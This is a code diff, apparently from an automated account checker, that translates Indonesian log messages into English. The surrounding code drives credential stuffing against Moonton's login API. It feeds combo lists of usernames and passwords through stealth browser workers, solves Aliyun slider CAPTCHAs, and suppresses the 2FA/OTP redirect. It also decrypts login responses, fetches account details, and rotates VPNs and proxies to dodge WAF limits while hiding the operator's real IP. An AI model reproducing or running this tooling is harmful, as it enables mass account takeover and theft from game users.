     async def probe_ovpns(self, use_cache: bool = True, cache_ttl_s: float = 21600.0) -> list[str]:
-        """Uji semua file .ovpn ke API Moonton (cache 6 jam + fast settle + parallel IP check, buang yang gagal, urut tercepat)."""
+        """Test all .ovpn files against Moonton API (6h cache + fast settle + parallel IP check, drop failures, sort fastest)."""
         if not self.ovpn_files:
             return []
         if os.name == 'nt':
             try:
                 import ctypes
                 if not ctypes.windll.shell32.IsUserAnAdmin():
-                    p_out(f"{c(RED)}[!] OpenVPN CLI di Windows butuh PowerShell Run as Administrator (netsh/TUN).{W}")
+                    p_out(f"{c(RED)}[!] OpenVPN CLI on Windows requires PowerShell Run as Administrator (netsh/TUN).{W}")
                     return []
             except Exception:
                 pass
@@ -3065,9 +3065,9 @@ class VpnCoordinator:
                 to_probe.append(cfg)
 
         if use_cache and (live or cached_drops):
-            p_out(f"{c(CYAN)}[*] Cache .ovpn (<6j): {len(live)} OK, {cached_drops} DROP | perlu uji: {len(to_probe)}/{total}{W}")
+            p_out(f"{c(CYAN)}[*] .ovpn cache (<6h): {len(live)} OK, {cached_drops} DROP | need probe: {len(to_probe)}/{total}{W}")
         if to_probe:
-            p_out(f"{c(CYAN)}[*] Menguji {len(to_probe)} config OpenVPN ke API Moonton (fast mode)...{W}")
+            p_out(f"{c(CYAN)}[*] Testing {len(to_probe)} OpenVPN configs against Moonton API (fast mode)...{W}")
 
         fatal_perm = False
         win_diag_tries = 0
@@ -3078,7 +3078,7 @@ class VpnCoordinator:
             if not ok_tun:
                 low_m = tun_msg.lower()
                 if os.name == 'nt' and (not self.ovpn_disable_dco) and ('netsh:' in low_m or 'command failed' in low_m):
-                    p_out(f" {c(GOLD)}[*] {name} netsh/DCO gagal -> coba TAP (--disable-dco)...{W}")
+                    p_out(f" {c(GOLD)}[*] {name} netsh/DCO failed -> trying TAP (--disable-dco)...{W}")
                     self.ovpn_disable_dco = True
                     ok_tun, tun_msg = await self.start_ovpn(cfg_override=cfg, timeout_s=9.0, settle_s=0.25)
                     low_m = tun_msg.lower()
@@ -3087,13 +3087,13 @@ class VpnCoordinator:
                     if any(k in low_m for k in ('access is denied', 'operation not permitted', 'auth_failed', 'cannot open tun')):
                         fatal_perm = True
                         if os.name == 'nt' and 'auth_failed' not in low_m:
-                            p_out(f" {c(GOLD)}[!] Tip Windows: jalankan terminal sebagai Administrator agar OpenVPN bisa membuat TUN.{W}")
+                            p_out(f" {c(GOLD)}[!] Windows tip: run terminal as Administrator so OpenVPN can create TUN.{W}")
                         elif os.name != 'nt' and 'auth_failed' not in low_m:
                             is_root = hasattr(os, 'geteuid') and os.geteuid() == 0
                             if is_root and ('cannot open tun' in low_m or 'no such file' in low_m):
-                                p_out(f" {c(GOLD)}[!] Tip Proxmox/LXC: /dev/net/tun belum aktif di host; tambahkan device passthrough di host node.{W}")
+                                p_out(f" {c(GOLD)}[!] Proxmox/LXC tip: /dev/net/tun is not enabled on host; add device passthrough on host node.{W}")
                             elif not is_root:
-                                p_out(f" {c(GOLD)}[!] Tip Linux: jalankan script dengan sudo.{W}")
+                                p_out(f" {c(GOLD)}[!] Linux tip: run the script with sudo.{W}")
                         break
                     try:
                         cache[name] = {'sig': self._ovpn_sig(cfg), 'ts': time.time(), 'ok': False, 'reason': tun_msg[:40]}
@@ -3123,26 +3123,26 @@ class VpnCoordinator:
                 dco_was_forced = self.ovpn_disable_dco
                 await self.stop_ovpn()
                 if not dco_was_forced:
-                    p_out(f" {c(GOLD)}[*] {name} konek tapi tidak tembus ({mt_reason}) -> coba fallback TAP (--disable-dco)...{W}")
+                    p_out(f" {c(GOLD)}[*] {name} connected but unreachable ({mt_reason}) -> trying TAP fallback (--disable-dco)...{W}")
                     self.ovpn_disable_dco = True
                     ok2, _ = await self.start_ovpn(cfg_override=cfg, timeout_s=9.0, settle_s=0.5)
                     if ok2:
                         ok_mt, mt_reason, ms = await _probe_direct_moonton_ms(timeout_s=4.0)
                 if ok_mt and not dco_was_forced:
-                    p_out(f" {c(GREEN)}[*] Mode TAP (--disable-dco) berhasil menembus API Moonton! ✓{W}")
+                    p_out(f" {c(GREEN)}[*] TAP mode (--disable-dco) reached Moonton API! ✓{W}")
                 else:
                     await self.stop_ovpn()
-                    p_out(f" {c(GOLD)}[*] Masih gagal -> coba bypass block-outside-dns...{W}")
+                    p_out(f" {c(GOLD)}[*] Still failing -> trying block-outside-dns bypass...{W}")
                     self.ovpn_ignore_dns_block = True
                     ok3, _ = await self.start_ovpn(cfg_override=cfg, timeout_s=9.0, settle_s=0.5)
                     if ok3:
                         ok_mt, mt_reason, ms = await _probe_direct_moonton_ms(timeout_s=4.0)
                     if ok_mt:
-                        p_out(f" {c(GREEN)}[*] Mode bypass block-outside-dns berhasil! ✓{W}")
+                        p_out(f" {c(GREEN)}[*] block-outside-dns bypass mode succeeded! ✓{W}")
                     else:
                         if ok3:
                             raw_ip_chk = await fetch_public_ip(timeout_s=3.0)
-                            p_out(f" {c(GOLD)}[DIAG] Exit IP check saat tunnel aktif: {raw_ip_chk}{W}")
+                            p_out(f" {c(GOLD)}[DIAG] Exit IP check while tunnel active: {raw_ip_chk}{W}")
                         self.ovpn_disable_dco = dco_was_forced
                         self.ovpn_ignore_dns_block = False
 
@@ -3180,7 +3180,7 @@ class VpnCoordinator:
         live.sort(key=lambda x: x[0] + (400 if self._ovpn_is_tcp(x[1]) else 0) - min(80, int(self.node_score(x[1]) * 20)))
         self.ovpn_files = [cfg for _, cfg, _ in live]
         self.ovpn_idx = 0
-        p_out(f" {c(GREEN)}[ OK ]{W} {len(live)}/{total} OpenVPN lolos uji API Moonton (tercepat: {os.path.basename(live[0][1])} {live[0][0]}ms)")
+        p_out(f" {c(GREEN)}[ OK ]{W} {len(live)}/{total} OpenVPN passed Moonton API test (fastest: {os.path.basename(live[0][1])} {live[0][0]}ms)")
         return self.ovpn_files
 
     def _drop_probe_cache_entry(self, cfg_name: str):
@@ -3198,13 +3198,13 @@ class VpnCoordinator:
         await self._preserve_linux_vps_routes()
         await self._cleanup_win_ovpn_state()
         if not _TUI_ACTIVE:
-            p_out(f"{c(CYAN)}[*] Menghubungkan OpenVPN tercepat ({os.path.basename(self.ovpn_files[0])})...{W}")
+            p_out(f"{c(CYAN)}[*] Connecting fastest OpenVPN ({os.path.basename(self.ovpn_files[0])})...{W}")
         for _ in range(min(10, len(self.ovpn_files))):
             cur_cfg = self._pick_next_ovpn()
             cur_cfg_name = os.path.basename(cur_cfg)
             ok, info = await self.start_ovpn(cfg_override=cur_cfg, timeout_s=12.0)
             if (not ok) and os.name == 'nt' and (not self.ovpn_disable_dco) and ('netsh:' in info.lower() or 'command failed' in info.lower()):
-                p_out(f"{c(GOLD)}[*] {cur_cfg_name} netsh/DCO gagal -> coba fallback TAP (--disable-dco)...{W}")
+                p_out(f"{c(GOLD)}[*] {cur_cfg_name} netsh/DCO failed -> trying TAP fallback (--disable-dco)...{W}")
                 self.ovpn_disable_dco = True
                 ok, info = await self.start_ovpn(cfg_override=cur_cfg, timeout_s=12.0)
             if ok:
@@ -3218,24 +3218,24 @@ class VpnCoordinator:
                     stats_dict['proxy_label'] = self.label()
                     _PERF.resume()
                     if not _TUI_ACTIVE:
-                        p_out(f"{c(GREEN)}[*] OpenVPN terhubung [{info}] {ms}ms (IP: {self.current_ip}) ✓{W}")
+                        p_out(f"{c(GREEN)}[*] OpenVPN connected [{info}] {ms}ms (IP: {self.current_ip}) ✓{W}")
                     return True
-                p_out(f"{c(GOLD)}[!] OpenVPN {info} tidak tembus API Moonton ({mt_reason}), coba berikutnya...{W}")
+                p_out(f"{c(GOLD)}[!] OpenVPN {info} could not reach Moonton API ({mt_reason}), trying next...{W}")
                 self._penalize_current_ovpn()
                 self._drop_probe_cache_entry(cur_cfg_name)
                 await self.stop_ovpn()
             else:
-                p_out(f"{c(RED)}[!] OpenVPN gagal start: {info}{W}")
+                p_out(f"{c(RED)}[!] OpenVPN failed to start: {info}{W}")
                 low_i = info.lower()
                 if os.name == 'nt' and any(k in low_i for k in ('denied', 'tun', 'tap', 'route', 'privileg')):
-                    p_out(f"{c(GOLD)}[!] Tip Windows: jalankan terminal sebagai Administrator agar OpenVPN bisa buat interface TUN.{W}")
+                    p_out(f"{c(GOLD)}[!] Windows tip: run terminal as Administrator so OpenVPN can create a TUN interface.{W}")
                     return False
                 elif os.name != 'nt' and any(k in low_i for k in ('permitted', 'tun', 'permission', 'no such file')):
                     is_root = hasattr(os, 'geteuid') and os.geteuid() == 0
                     if is_root:
-                        p_out(f"{c(GOLD)}[!] Tip Proxmox/LXC: /dev/net/tun belum aktif di host; tambahkan device passthrough di host node.{W}")
+                        p_out(f"{c(GOLD)}[!] Proxmox/LXC tip: /dev/net/tun is not enabled on host; add device passthrough on host node.{W}")
                     else:
-                        p_out(f"{c(GOLD)}[!] Tip Linux: jalankan dengan sudo untuk interface TUN.{W}")
+                        p_out(f"{c(GOLD)}[!] Linux tip: run with sudo for TUN interface.{W}")
                     return False
                 self._penalize_current_ovpn()
                 self._drop_probe_cache_entry(cur_cfg_name)
@@ -3275,7 +3275,7 @@ class VpnCoordinator:
             if self.ovpn_failed:
                 raise RuntimeError("OpenVPN rotation failed - stopping worker to protect IP")
         if self._ovpn_proc is None or self._ovpn_proc.returncode is not None:
-            _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}OpenVPN terputus mid-run -> rotasi darurat...{W}")
+            _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}OpenVPN disconnected mid-run -> emergency rotate...{W}")
             await self.coordinate('ovpn_drop', self.epoch, browser_state, stats_dict)
             if self.ovpn_failed:
                 raise RuntimeError("OpenVPN rotation failed - stopping worker to protect IP")
@@ -3339,7 +3339,7 @@ class VpnCoordinator:
                         nxt_name = os.path.basename(nxt_cfg)
                         nxt_idx = self.ovpn_files.index(nxt_cfg) + 1 if nxt_cfg in self.ovpn_files else ((_ov_try % len(self.ovpn_files)) + 1)
                         if not _TUI_ACTIVE:
-                            p_out(f"\n{c(GOLD)}[*] VPN {trigger}: rotasi OpenVPN #{nxt_idx}/{len(self.ovpn_files)} ({nxt_name})...{W}")
+                            p_out(f"\n{c(GOLD)}[*] VPN {trigger}: rotating OpenVPN #{nxt_idx}/{len(self.ovpn_files)} ({nxt_name})...{W}")
                         else:
                             _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}OVPN #{nxt_idx}: {nxt_name[:26]}{W}")
                             render_dashboard(force=True)
@@ -3348,7 +3348,7 @@ class VpnCoordinator:
                             last_ov_err = info_s
                             self._penalize_current_ovpn()
                             if not _TUI_ACTIVE:
-                                p_out(f"{c(RED)}[!] OpenVPN rotasi gagal: {info_s}{W}")
+                                p_out(f"{c(RED)}[!] OpenVPN rotation failed: {info_s}{W}")
                             else:
                                 _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}OVPN err: {info_s[:28]}{W}")
                             continue
@@ -3358,7 +3358,7 @@ class VpnCoordinator:
                             break
                         last_ov_err = mt_reason
                         if not _TUI_ACTIVE:
-                            p_out(f"{c(GOLD)}[!] OpenVPN {info_s} gagal ke API Moonton ({mt_reason}), ganti config berikutnya...{W}")
+                            p_out(f"{c(GOLD)}[!] OpenVPN {info_s} failed to reach Moonton API ({mt_reason}), switching to next config...{W}")
                         else:
                             _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}OVPN drop: {mt_reason[:24]}{W}")
                         self._penalize_current_ovpn()
@@ -3366,14 +3366,14 @@ class VpnCoordinator:
                     if not cmd_ok:
                         self.ovpn_failed = True
                         self.epoch += 1
-                        raise RuntimeError(f"Semua OpenVPN gagal rotasi ({last_ov_err[:50]}) - dihentikan agar IP asli tidak bocor")
+                        raise RuntimeError(f"All OpenVPN rotations failed ({last_ov_err[:50]}) - stopped to prevent leaking real IP")
                     if self.ip_check:
                         new_ip = await fetch_public_ip(timeout_s=3.0)
                         if new_ip != 'unknown':
                             self.current_ip = new_ip
                 elif self.vpn_cmd:
                     if not _TUI_ACTIVE:
-                        p_out(f"\n{c(GOLD)}[*] VPN {trigger}: menjalankan --vpn-cmd...{W}")
+                        p_out(f"\n{c(GOLD)}[*] VPN {trigger}: running --vpn-cmd...{W}")
                     kw = {'stdout': asyncio.subprocess.PIPE, 'stderr': asyncio.subprocess.PIPE}
                     if os.name != 'nt':
                         kw['start_new_session'] = True
@@ -3408,10 +3408,10 @@ class VpnCoordinator:
                             self.current_ip = new_ip
                 elif self.vpn_wait:
                     if self.ip_check and old_ip != 'unknown':
-                        msg_wait = f"Ganti VPN! IP: {old_ip}"
+                        msg_wait = f"Switch VPN! IP: {old_ip}"
                         _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}{msg_wait}{W}")
                         if not _TUI_ACTIVE:
-                            p_out(f"\n{c(GOLD)}[*] VPN {trigger}: silakan ganti server VPN (IP saat ini: {old_ip})...{W}")
+                            p_out(f"\n{c(GOLD)}[*] VPN {trigger}: please switch VPN server (current IP: {old_ip})...{W}")
                         deadline = time.monotonic() + 300.0
                         ip_changed = False
                         while time.monotonic() < deadline:
@@ -3422,17 +3422,17 @@ class VpnCoordinator:
                                 ip_changed = True
                                 break
                         if not ip_changed and not _TUI_ACTIVE:
-                            p_out(f"{c(GOLD)}[!] Timeout 300s menunggu IP VPN berubah (tetap {old_ip}){W}")
+                            p_out(f"{c(GOLD)}[!] Timeout 300s waiting for VPN IP change (still {old_ip}){W}")
                     elif _IS_TTY and not _TUI_ACTIVE:
-                        p_out(f"\n{c(GOLD)}[*] VPN {trigger}: ganti server VPN lalu tekan Enter...{W}")
+                        p_out(f"\n{c(GOLD)}[*] VPN {trigger}: switch VPN server then press Enter...{W}")
                         await asyncio.to_thread(input)
                     else:
                         if not _TUI_ACTIVE:
-                            p_out(f"\n{c(GOLD)}[*] VPN {trigger}: cooldown {int(self.waf_cooldown)}s (IP tidak terdeteksi)...{W}")
+                            p_out(f"\n{c(GOLD)}[*] VPN {trigger}: cooldown {int(self.waf_cooldown)}s (IP not detected)...{W}")
                         await asyncio.sleep(self.waf_cooldown)
                 else:
                     if not _TUI_ACTIVE:
-                        p_out(f"\n{c(GOLD)}[*] VPN {trigger}: cooldown {int(self.waf_cooldown)}s agar limit pulih...{W}")
+                        p_out(f"\n{c(GOLD)}[*] VPN {trigger}: cooldown {int(self.waf_cooldown)}s to let limit recover...{W}")
                     await asyncio.sleep(self.waf_cooldown)
                     if self.ip_check:
                         new_ip = await fetch_public_ip(timeout_s=3.0)
@@ -3446,12 +3446,12 @@ class VpnCoordinator:
                 if cmd_ok and ip_changed:
                     self.rotations += 1
                     if not _TUI_ACTIVE:
-                        p_out(f"{c(GREEN)}[*] VPN lanjut (IP: {self.current_ip}) ✓{W}")
+                        p_out(f"{c(GREEN)}[*] VPN resumed (IP: {self.current_ip}) ✓{W}")
                     else:
                         _LIVE_LOGS.append(f" {c(GREEN)}*{W}  {c(GREEN)}VPN resume ({self.current_ip}){W}")
                 else:
                     if not _TUI_ACTIVE:
-                        p_out(f"{c(GOLD)}[!] VPN lanjut tanpa konfirmasi rotasi (IP: {self.current_ip}){W}")
+                        p_out(f"{c(GOLD)}[!] VPN resumed without rotation confirmation (IP: {self.current_ip}){W}")
                     else:
                         _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}VPN unconfirmed ({self.current_ip}){W}")
                 self.epoch += 1
@@ -3506,7 +3506,7 @@ async def launch_browser_smart(headless=True, humanize=True):
                 )
                 _USING_STEALTH_PATCH = False
                 mode_lbl = "Pro" if lic_key else "Free (0.6.5 keyless)"
-                if not _TUI_ACTIVE: p_out(f"{c(GREEN)}[*] CloakBrowser {mode_lbl} [{_PLAT['tag']}] siap ✓{W}")
+                if not _TUI_ACTIVE: p_out(f"{c(GREEN)}[*] CloakBrowser {mode_lbl} [{_PLAT['tag']}] ready ✓{W}")
                 try:
                     _driver_pid = b._impl_obj._connection._transport._proc.pid
                 except Exception:
@@ -3524,17 +3524,17 @@ async def launch_browser_smart(headless=True, humanize=True):
                 last_err = e
                 if _try < 2:
                     wait_s = (10.0 if _try == 0 else 15.0) if 'session limit' in str(e).lower() else 2.0
-                    dbg(f"CloakBrowser launch retry {_try + 1}/3: {e} (tunggu {int(wait_s)}s)")
+                    dbg(f"CloakBrowser launch retry {_try + 1}/3: {e} (wait {int(wait_s)}s)")
                     await asyncio.sleep(wait_s)
                     continue
         if 'session limit' in str(last_err or '').lower() and not _TUI_ACTIVE:
             p_out(f"\n  {c(RED)}[!] CloakBrowser Pro: session limit reached!{W}")
-            p_out(f"  {c(GOLD)}    Tunggu ~4 menit agar seat lama bebas, atau tutup sesi lain.{W}\n")
+            p_out(f"  {c(GOLD)}    Wait ~4 minutes for the old seat to clear, or close another session.{W}\n")
         if PROXY_ENABLED and not (_PLAT['is_proot'] or _PLAT['arch'] in ('aarch64', 'arm64')):
-            raise RuntimeError(f"CloakBrowser gagal launch ({last_err}) — batalkan fallback non-stealth agar tidak boros proxy")
-        dbg(f"CloakBrowser gagal ({last_err}) → beralih ke Playwright/System Chromium")
+            raise RuntimeError(f"CloakBrowser failed to launch ({last_err}) — aborting non-stealth fallback to avoid wasting proxy")
+        dbg(f"CloakBrowser failed ({last_err}) → falling back to Playwright/System Chromium")
     elif _PLAT['is_termux_native']:
-        dbg("Termux-Native (Bionic) terdeteksi → memakai system Chromium + Playwright")
+        dbg("Termux-Native (Bionic) detected → using system Chromium + Playwright")
 
     from playwright.async_api import async_playwright
     pw = await async_playwright().start()
@@ -3551,7 +3551,7 @@ async def launch_browser_smart(headless=True, humanize=True):
             _kill_driver_tree()
         _driver_pid = None
         _pw_instance = None
-        raise RuntimeError("Termux-Native butuh chromium: jalankan 'pkg update && pkg install chromium' (atau gunakan proot-distro ubuntu)")
+        raise RuntimeError("Termux-Native requires chromium: run 'pkg update && pkg install chromium' (or use proot-distro ubuntu)")
     try:
         b = None
         if sys_bin:
@@ -3564,7 +3564,7 @@ async def launch_browser_smart(headless=True, humanize=True):
         _USING_STEALTH_PATCH = True
         if not _TUI_ACTIVE:
             lbl = os.path.basename(sys_bin) if sys_bin else "Playwright Chromium"
-            p_out(f"{c(GOLD)}[*] {lbl} [{_PLAT['tag']}] aktif (VPN stealth patch){W}")
+            p_out(f"{c(GOLD)}[*] {lbl} [{_PLAT['tag']}] active (VPN stealth patch){W}")
         try:
             _driver_pid = b._impl_obj._connection._transport._proc.pid
         except Exception:
@@ -3592,7 +3592,7 @@ def build_login_payload(user: str, passw: str) -> dict:
     }
 
 async def do_fast_http_post(page, user: str, passw: str, wid: int = 0) -> tuple[str, dict]:
-    """Tembak HTTP POST langsung dari dalam session browser yang sudah lolos slider."""
+    """Send direct HTTP POST from inside a browser session that already passed the slider."""
     payload = build_login_payload(user, passw)
     try:
         resp = await page.evaluate(
@@ -3649,7 +3649,7 @@ async def do_fast_http_post(page, user: str, passw: str, wid: int = 0) -> tuple[
 
 # ── Core Browser Login via Manual Form Typing ────────────────────────────────
 async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, waf_lock: asyncio.Lock | None = None) -> tuple[str, dict]:
-    """Submit form dan tangkap respons login menggunakan Direct Vue Bridge + Fallback Natural Typing."""
+    """Submit form and capture login response using Direct Vue Bridge + Fallback Natural Typing."""
     api_result = {"json": None, "raw": None, "had_waf": False, "waf_html": False, "proxy_err": False, "proxy_407": False}
     resp_event = asyncio.Event()
     req_sent = asyncio.Event()
@@ -3739,7 +3739,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
     page.on("request", on_req)
     page.on("response", on_resp)
     try:
-        # 1. Langsung tembak Vue XHR tanpa wait_for_selector IPC roundtrip (fallback wait jika DOM hilang)
+        # 1. Trigger Vue XHR directly without wait_for_selector IPC roundtrip (fallback wait if DOM missing)
         dbg(f"w{wid:02d} check {user}")
         _vue_js = """([u, p]) => {
             let el = document.querySelector('.content-but');
@@ -3749,7 +3749,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                 el = el.parentElement;
             }
             if (!formComp) return false;
-            // ponytail: cegah Vue pindah ke halaman OTP saat kena 2FA (1086)
+            // ponytail: prevent Vue from redirecting to the OTP page on 2FA (1086)
             formComp.jump = function() {};
             if (formComp.$router) formComp.$router.push = function() {};
             formComp.submitState = false;
@@ -3851,7 +3851,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
             if btn: await btn.click()
             else: await page.keyboard.press('Enter')
 
-        # 3. Fast client-validation check: hanya return INVALID bila client error benar-benar muncul (hindari false INVALID saat Aliyun JS lambat >2s)
+        # 3. Fast client-validation check: only return INVALID when a client error actually appears (avoid false INVALID when Aliyun JS takes >2s)
         if not req_sent.is_set() and not resp_event.is_set():
             try:
                 await asyncio.wait_for(req_sent.wait(), timeout=3.5)
@@ -3916,7 +3916,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     ok_waf = await solve_waf(page, ctx)
                 if not ok_waf:
                     break
-                # Periksa respons BARU yang mungkin sudah tiba selama solve_waf
+                # Check NEW response that may have arrived during solve_waf
                 if api_result["proxy_407"] and not api_result["json"]:
                     return 'ERR', {'message': '407_TRAFFIC_EXHAUSTED', 'proxy_407': True}
                 if api_result["proxy_err"] and not api_result["had_waf"] and not api_result["json"]:
@@ -4002,7 +4002,7 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                     pass
             return 'ERR', {'message': 'timeout_waiting_response'}
 
-        # 4. Dekripsi data jika terenkripsi (VALID / OTP)
+        # 4. Decrypt payload data if encrypted (VALID / OTP)
         if isinstance(res_json.get('data'), str) and len(res_json['data']) > 20:
             decrypted = decrypt_payload(res_json['data'])
             if decrypted:
@@ -4185,15 +4185,15 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                     if code == 404 and 'lease' in str(err_r).lower():
                         _VPNPOOL_CFG['api_lease_id'] = ''
                         _VPNPOOL_CFG['api_lease_dead'] = True
-                        _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}Lease ufasproxy mati (404) — hentikan worker{W}")
+                        _LIVE_LOGS.append(f" {c(RED)}!{W}  {c(RED)}ufasproxy lease dead (404) — stopping workers{W}")
                     elif code == 503:
                         _VPNPOOL_CFG['dead_proxies'].add(pk)
                         _VPNPOOL_CFG['dead_proxies'].add(srv)
                         _VPNPOOL_CFG['proxy_urls'].pop(pk, None)
-                        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}API slot #{port_lbl} mati (503) — dinonaktifkan{W}")
+                        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}API slot #{port_lbl} dead (503) — disabled{W}")
                     else:
                         _PROXY_FAILS[pk] = min(_PROXY_FAILS.get(pk, 0), 1)
-                        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}API slot #{port_lbl} gagal rotasi{W}")
+                        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}API slot #{port_lbl} failed to rotate{W}")
                     dbg(f"api rotate slot #{port_lbl} failed ({code}): {err_r}")
                 return
             async with lk:
@@ -4223,7 +4223,7 @@ def _maybe_rotate_vpnpool_slot(proxy: dict | None):
                     _PROXY_FAILS[pk] = 0
                     _LIVE_LOGS.append(f" {c(CYAN)}*{W}  {c(CYAN)}VPN Pool slot #{slot} rotated ✓{W}")
                 else:
-                    _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}VPN Pool slot #{slot} gagal rotasi{W}")
+                    _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}VPN Pool slot #{slot} failed to rotate{W}")
         except asyncio.CancelledError:
             if p is not None and p.returncode is None:
                 _kill_pid_tree(p.pid)
@@ -4438,7 +4438,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                      ensure_browser=None, browser_state=None, acct_retries=None,
                      wave_limit: int = 0, wave_idx: int = 0, vpn_coord=None):
     """
-    Worker 1/2-tab per browser context dengan Direct Vue Bridge + Aliyun slider solver.
+    1/2-tab worker per browser context with Direct Vue Bridge + Aliyun slider solver.
     """
     if wave_limit and stats['checked'] >= wave_limit:
         return
@@ -4531,7 +4531,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         await p.goto(LOGIN_PAGE, wait_until="domcontentloaded", timeout=15000)
 
     async def open_context_and_page(max_attempts: int = 4, rotate_ip: bool = False) -> bool:
-        """Buka context baru pada sticky proxy + navigasi ke login page."""
+        """Open a new context on sticky proxy + navigate to login page."""
         nonlocal worker_epoch, ctx_vpn_epoch, ctx, page, page2, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv
         if wave_limit and stats['checked'] >= wave_limit:
             return False
@@ -4778,7 +4778,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     if bad_reg and bad_reg not in ('proxy', 'direct'):
                         async with _get_rotation_lock():
                             _TUNNEL_BLACKLIST.add(bad_reg)
-                        dbg(f"w{wid} region [{bad_reg.upper()}] di-blacklist")
+                        dbg(f"w{wid} region [{bad_reg.upper()}] blacklisted")
                 dbg(f"w{wid} open_ctx attempt {attempt}/{max_attempts}: {err_s[:70]}")
                 await _close_ctx()
                 if attempt == max_attempts:
@@ -4788,7 +4788,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         return False
 
     async def ensure_slider_cleared() -> bool:
-        """Pastikan slider Aliyun diselesaikan sekali per context, lalu buka Tab 2 pipelining."""
+        """Ensure Aliyun slider is solved once per context, then open Tab 2 pipelining."""
         nonlocal slider_cleared, page2
         if slider_cleared:
             return True
@@ -4846,7 +4846,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 )
             _PERF.record_stall('lookup', time.monotonic() - _tlk)
             if _res_info is None:
-                _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info gagal/kosong untuk GUID {guid_int} ({upas.split(':',1)[0]}){W}")
+                _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info failed/empty for GUID {guid_int} ({upas.split(':',1)[0]}){W}")
             return _res_info
         except Exception as ie:
             _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info timeout/err GUID {guid_int}: {type(ie).__name__}{W}")
@@ -5375,7 +5375,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         if not await _open_ready_ctx(max_tries=4):
             if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                 return
-            if not _TUI_ACTIVE: p_out(f"{c(RED)}[!] Worker {wid} gagal startup, mencoba restart...{W}")
+            if not _TUI_ACTIVE: p_out(f"{c(RED)}[!] Worker {wid} failed startup, retrying...{W}")
             if combo_q.pending > 0:
                 raise RuntimeError(f"w{wid}_startup_failed")
             return
@@ -5435,7 +5435,7 @@ def _has_ovpn_auth(d: str) -> bool:
         return False
 
 def _discover_ovpn_dirs(base_dir: str = BASE) -> list[tuple[str, str, int]]:
-    """Temukan folder berisi *.ovpn (vpns/, vpns/<provider>/, serta subfolder root seperti vpn-proton/)."""
+    """Discover folders containing *.ovpn (vpns/, vpns/<provider>/, and root subfolders such as vpn-proton/)."""
     out: list[tuple[str, str, int]] = []
     seen: set[str] = set()
     skip = {'input', 'output', '__pycache__'}
@@ -5479,7 +5479,7 @@ def _resolve_ovpn_dir_input(raw: str, base_dir: str = BASE) -> str:
     return in_base if os.path.isdir(in_base) else os.path.abspath(s)
 
 def _detect_vps_hw() -> dict:
-    """Deteksi cepat kapasitas CPU & RAM bebas (memperhitungkan limit cgroup LXC/Docker)."""
+    """Quick detection of free CPU & RAM capacity (respects LXC/Docker cgroup limits)."""
     cpus = float(os.cpu_count() or 2)
     avail_mb = 2048.0
     total_mb = 2048.0
@@ -5517,7 +5517,7 @@ def _detect_vps_hw() -> dict:
                 swap_mb = mi.get('SwapTotal', 0.0)
         except Exception:
             pass
-        # Hormati limit cgroup (Proxmox LXC / Docker) bila lebih kecil dari /proc
+        # Respect cgroup limits (Proxmox LXC / Docker) if lower than /proc
         for c_max_p, c_cur_p in (
             ('/sys/fs/cgroup/memory.max', '/sys/fs/cgroup/memory.current'),
             ('/sys/fs/cgroup/memory/memory.limit_in_bytes', '/sys/fs/cgroup/memory/memory.usage_in_bytes'),
@@ -5556,7 +5556,7 @@ def _detect_vps_hw() -> dict:
     return {'cpus': round(cpus, 1), 'total_mb': int(total_mb), 'avail_mb': int(avail_mb), 'hw_max': hw_max, 'no_swap': no_swap}
 
 def _read_linux_cpu_ticks() -> tuple[int, int] | None:
-    """Baca (total_ticks, steal_ticks) dari /proc/stat Linux untuk deteksi VPS oversubscribed."""
+    """Read (total_ticks, steal_ticks) from Linux /proc/stat to detect oversubscribed VPS."""
     if os.name == 'nt':
         return None
     try:
@@ -5571,29 +5571,29 @@ def _read_linux_cpu_ticks() -> tuple[int, int] | None:
     return None
 
 def _calc_auto_safe_cap(cpus: float, avail_mb: float, t1_js_ms: float, steal_pct: float = 0.0, no_swap: bool = False) -> int:
-    """Hitung batas worker aman berbasis kecepatan pure V8+DOM nyata (ms), CPU steal, & RAM tanpa swap."""
+    """Compute safe worker limit based on real V8+DOM speed (ms), CPU steal, and swapless RAM."""
     res_mb, per_ctx_mb = (600.0, 185.0) if no_swap else (450.0, 160.0)
     ram_cap = max(1, int(max(0.0, avail_mb - res_mb) / per_ctx_mb)) if avail_mb > 0 else 8
     if steal_pct >= 10.0 or t1_js_ms >= 250.0:
-        mult = 1.0   # DO / Xeon lambat atau host oversubscribed
